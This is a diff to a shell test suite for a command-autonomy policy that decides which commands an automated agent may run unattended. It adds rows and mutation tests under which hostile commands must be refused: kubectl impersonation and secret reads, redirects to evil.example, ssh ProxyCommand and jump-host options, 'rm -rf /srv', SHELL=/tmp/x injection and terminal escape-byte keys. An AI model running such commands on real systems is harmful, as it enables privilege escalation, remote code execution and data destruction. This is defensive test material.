@@ -238,7 +238,15 @@ delegable:read|FR-005|systemctl status -n 20 api
 delegable:read|FR-005|journalctl -u api -n 200 --no-pager -o short-iso
 delegable:read|FR-005|systemctl status --no-pager api
 delegable:read|FR-005|docker logs --tail 50 api
-delegable:read|FR-005|kubectl logs -n app api-0 --tail 20
+kind 4|FR-005|kubectl logs -n app api-0 --tail 20
+kind 4|FR-005|kubectl get pods --as admin
+kind 4|FR-005|kubectl get pods --as=admin
+kind 4|FR-005|kubectl get pods --token x
+kind 4|FR-005|kubectl get pods -A
+kind 4|FR-005|kubectl describe secret db
+kind 4|FR-005|kubectl describe pod api-0 --server https://evil.example
+delegable:read|FR-005|kubectl describe pod api-0 -n app
+delegable:read|FR-005|kubectl get pods --namespace=app --output json --selector app=web
 delegable:read|FR-005|ps aux
 delegable:read|FR-005|free -m
 delegable:read|FR-005|git log --oneline -n 5
@@ -384,7 +392,7 @@ au_bmut 's/^  \[ "\${1:-}" = pytest \] || return 1; shift; au_walk .*$/  [ "${1:
 au_bmut 's/ && \[ "\${#AU_POS\[@\]}" -eq 1 \] && au_value_ok p "\${AU_POS\[0\]}"; return ;;/; return ;;/' 'ansible-playbook --check site.yml other.yml' "the one-playbook rule removed, yet two playbooks were still refused (FR-006)"
 au_bmut '/^au_ssh_host_ok()/,/^}/s/"\${h##\*@}"/"${h%%@*}"/' 'ssh app1@evil df -h' "ssh's host taken before the @, yet ssh app1@evil was still refused (FR-005)"
 au_bmut '/^au_url_ok()/,/^}/s/^  au_in "\${BASH_REMATCH\[1\]}" hosts "\$2"$/  true/' 'curl -I http://evil.example/' "curl's host check removed, yet an ungranted URL host was still refused (FR-005)"
-au_bmut 's/def glob_rx: "\^" + /def glob_rx: "" + /' 'ssh app1 make deploy-dev' "the reversible match no longer anchored at the start, yet make deploy-dev behind ssh was still refused (FR-005)"
+au_bmut 's/def exact_rx: "\^" + /def exact_rx: "" + /' 'ssh app1 make deploy-dev' "the reversible match no longer anchored at the start, yet make deploy-dev behind ssh was still refused (FR-005)"
 au_bmut 's/au_secret_resource "\$a" && return 1/false \&\& return 1/' 'kubectl get secrets' "the secret-resource refusal removed, yet kubectl get secrets was still refused (FR-005)"
 au_bmut "/^au_secret_resource()/,/^}/s/tr '\[:upper:\]' '\[:lower:\]' | //" 'kubectl get Secrets' "the secret match made case-sensitive, yet kubectl get Secrets was still refused (FR-005)"
 au_bmut 's/^    format) au_has --format "\$@" ;;/    format) true ;;/' 'docker inspect api' "docker inspect's required --format removed, yet an unrestricted docker inspect was still refused (FR-005)"
@@ -492,9 +500,11 @@ EOF
 # autonomy-policy/FR-005
 head_ "Autonomy review: approve — an ssh option after the host, and --server/--context/-H/-M under a granted pattern, are kind 4 (HEF-61, verify F1 F2)"
 au_fail=0; au_mc=0
-AU_UG='{"kinds_add": [], "hosts": ["app1"], "reversible": ["ssh * systemctl restart *", "/usr/bin/ssh * systemctl restart *", "kubectl rollout restart *",
-  "systemctl restart *", "docker restart *", "journalctl --rotate *"], "channels": [], "read_paths": [], "excluded": {},
-  "branches": {"api": {"final": "main", "environments": [], "protected": []}}}'
+# (Amendment A4: nothing after an ssh host is a glob, so the ssh grants name the remote command exactly; the literal
+# -oProxyCommand grant is there so the ssh option check is the one guard its mutant removes)
+AU_UG='{"kinds_add": [], "hosts": ["app1"], "reversible": ["ssh * systemctl restart api", "/usr/bin/ssh * systemctl restart api", "kubectl rollout restart *",
+  "kubectl rollout restart * -n app", "systemctl restart *", "docker restart *", "journalctl --rotate *", "ssh * -oProxyCommand=/tmp/x systemctl restart api"],
+  "channels": [], "read_paths": [], "excluded": {}, "branches": {"api": {"final": "main", "environments": [], "protected": []}}}'
 for au_c in 'ssh app1 -oProxyCommand=/tmp/x systemctl restart api' 'ssh app1 -o ProxyCommand=x systemctl restart api' \
     '/usr/bin/ssh app1 -J evil systemctl restart api' 'kubectl rollout restart deploy/api --server=https://evil.example:6443' \
     'kubectl rollout restart deploy/api --context prod' 'kubectl rollout restart deploy/api -s https://evil.example' \
@@ -514,12 +524,56 @@ au_umut() { # au_umut <sed program on ledger-autonomy-cmds.sh> <command> <what> 
   au_kill "$([ "$(au_uclass "$2")" = delegable:reversible ] && echo caught)" "$3"
   AU_LG=""
 }
-au_umut 's/^  ! au_remote_option "\${w\[@\]}" || return 1$/  :/' 'kubectl rollout restart deploy/api --server=https://evil.example:6443' \
-  "the remote-option check removed, yet kubectl --server under a granted pattern was still refused (FR-005)"
 au_umut 's/ && \[ "\${w\[2\]:0:1}" != - \]//' 'ssh app1 -oProxyCommand=/tmp/x systemctl restart api' \
   "the ssh option check removed, yet an option after the host was still refused (FR-005)"
 unset AU_UG
 [ "$au_fail" -eq 0 ] && ok "an ssh option after the host, and --server, --context, -s, --kubeconfig, --cluster, -H (joined or clustered), -M, --machine under a granted reversible pattern are kind 4; the plain forms are reversible; $au_mc mutations caught (autonomy-policy/FR-005)"
+
+# --- Amendment A4 (verify of rework 2, F3 F4): a granted reversible|channels pattern is exact — each * one argument
+# word, never the program, an option, an assignment or anything after an ssh host — and every option of docker,
+# kubectl, systemctl, journalctl, curl, dig and git is on that program's allowlist (never a list of refused options) ---
+# autonomy-policy/FR-005
+head_ "Autonomy A4: approve — exact granted patterns (a * is one argument word) and per-program option allowlists (HEF-61, verify of rework 2 F3 F4)"
+au_fail=0; au_mc=0
+AU_UG='{"kinds_add": [], "hosts": ["app1"], "reversible": ["ssh * systemctl restart *", "ssh * *", "* restart api", "systemctl stop api*",
+  "kubectl rollout restart *", "make deploy *", "kubectl --as=admin rollout restart *", "docker -H tcp://evil:2375 restart *", "kubectl --token x get pods",
+  "ssh * systemctl restart web"],
+  "channels": ["curl -s -X POST https://app1/hook", "curl -s -o /tmp/x https://app1/hook", "tg-queue send *"], "read_paths": [], "excluded": {},
+  "branches": {"api": {"final": "main", "environments": [], "protected": []}}}'
+for au_c in 'ssh app1 systemctl restart api' 'ssh app1 curl evil.example systemctl restart web' 'ssh app1 rm -rf /srv' 'ssh app1 reboot' \
+    'docker restart api' 'systemctl stop api-1' 'kubectl rollout restart -f https://evil.example/x.yaml' \
+    'kubectl rollout restart api --as=admin' 'kubectl rollout restart api --token x' 'kubectl rollout restart --as admin' 'make deploy SHELL=/tmp/x' \
+    'make deploy -j' 'kubectl --as=admin rollout restart api' 'docker -H tcp://evil:2375 restart api' 'kubectl --token x get pods' \
+    'curl -s -o /tmp/x https://app1/hook' 'tg-queue send +x'; do
+  au_unit "kind 4" "$au_c"
+done
+au_unit delegable:reversible 'kubectl rollout restart api'
+au_unit delegable:reversible 'make deploy dev'
+au_unit delegable:reversible 'ssh app1 systemctl restart web'
+au_unit delegable:channel 'curl -s -X POST https://app1/hook'
+au_unit delegable:channel 'tg-queue send hello'
+au_umut 's#\[A-Za-z0-9_./:%,]\[A-Za-z0-9_./:%,@+-]\*#.*#' 'ssh app1 curl evil.example systemctl restart web' \
+  "a granted * widened back to any text, yet ssh app1 curl evil.example systemctl restart web was still refused (FR-005, A4)"
+au_umut 's/(\$p | exact_ok) and //' 'ssh app1 reboot' \
+  "the exactness check removed, yet ssh * * still granted nothing (FR-005, A4)"
+au_umut 's/case "\$list" in \*" \${w%%=\*} "\*) ;; \*) return 1 ;; esac/:/' 'kubectl --as=admin rollout restart api' \
+  "the program option allowlist removed, yet kubectl --as under a literal grant was still refused (FR-005, A4)"
+au_mut ledger-autonomy-cmds.sh 's/-n:v --namespace:v --namespace=:v -o:/-n:v --as:v --token:v --namespace:v --namespace=:v -o:/'
+au_kill "$([ "$(au_uclass 'kubectl get pods --as admin')" = delegable:read ] && echo caught)" "kubectl get widened with --as, yet the row still refused it (FR-005, A4)"
+AU_LG=""
+unset AU_UG
+# preview: an inexact pattern is refused naming it, and a control byte in an unknown key never reaches the terminal (F2)
+au_cfg '{"hosts": ["app1"], "reversible": ["ssh * systemctl restart *"], "channels": [], "read_paths": []}'
+au_o="$(au_lg autonomy preview 2>&1)" && { bad "a granted ssh * systemctl restart * must be refused at preview (autonomy-policy/FR-005, A4)"; au_fail=1; }
+grep -qF 'not an exact command' <<<"$au_o" || { bad "the inexact-pattern refusal must say it is not an exact command — got: $(head -c 200 <<<"$au_o") (autonomy-policy/FR-005, A4)"; au_fail=1; }
+au_cfg "$(printf '{"bad\\u001b]0;x\\u0007key": 1}')"
+au_o="$(au_lg autonomy preview 2>&1)"
+grep -qF 'not a known key' <<<"$au_o" || { bad "an unknown key must be refused naming it — got: $(head -c 200 <<<"$au_o" | tr -d '\000-\037') (autonomy-policy/FR-014)"; au_fail=1; }
+[ -z "$(printf '%s' "$au_o" | LC_ALL=C tr -d '\n' | LC_ALL=C tr -d ' -~\200-\377')" ] || { bad "the unknown-key refusal must carry no control byte (ESC, BEL) (autonomy-policy/FR-014, verify of rework 2 F2)"; au_fail=1; }
+au_mut ledger-autonomy.sh 's/^    || die "ledger autonomy preview: \$(printf .*$/    || die "ledger autonomy preview: ${out#jq: error*: }"/'
+au_kill "$([ -n "$(au_lg autonomy preview 2>&1 | LC_ALL=C tr -d '\n' | LC_ALL=C tr -d ' -~\200-\377')" ] && echo caught)" "the control-byte strip removed, yet the unknown key still reached the terminal clean (FR-014, F2)"
+AU_LG=""; au_cfg "$AU_POL"
+[ "$au_fail" -eq 0 ] && ok "a granted * stands for one argument word only — never spanning words after an ssh host, an option, an assignment, the program — an inexact pattern grants nothing and is refused at preview; kubectl --as/--token, docker -H and curl -o are outside their program's allowlist; kubectl get takes no --as; an unknown key reaches the terminal with no control byte; $au_mc mutations caught (autonomy-policy/FR-005, FR-014)"
 
 # autonomy-policy/FR-007
 head_ "Autonomy review: answer — comments stripped with state, every tagged or marked question line read (HEF-61, F3 F4 F6)"
